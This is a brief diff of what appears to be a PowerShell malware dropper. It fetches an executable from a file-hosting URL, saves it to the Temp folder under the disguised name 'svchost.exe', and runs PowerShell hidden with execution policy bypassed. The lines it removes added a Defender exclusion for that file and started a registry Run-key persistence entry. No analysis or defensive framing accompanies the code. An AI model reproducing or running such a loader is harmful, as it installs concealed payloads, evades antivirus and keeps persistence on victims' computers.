@@ -1,5 +1,4 @@
-"-ExecutionPolicy Bypass -WindowStyle Hidden -Command Add-MpPreference -ExclusionPath C:\Users\%USERNAME%\AppData\Local\Temp\svchost.exe 2>$null
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v
+"-ExecutionPolicy Bypass -WindowStyle Hidden -Command"
 $url = "https://store-na-phx-5.gofile.io/download/web/4298fe3e-887a-4bb2-8b5b-4fc4a2ae4db3/Build_protected.exe"
 $filePath = "C:\Users\%USERNAME%\AppData\Local\Temp\svchost.exe"
 Invoke-WebRequest -Uri $url -OutFile $filePath
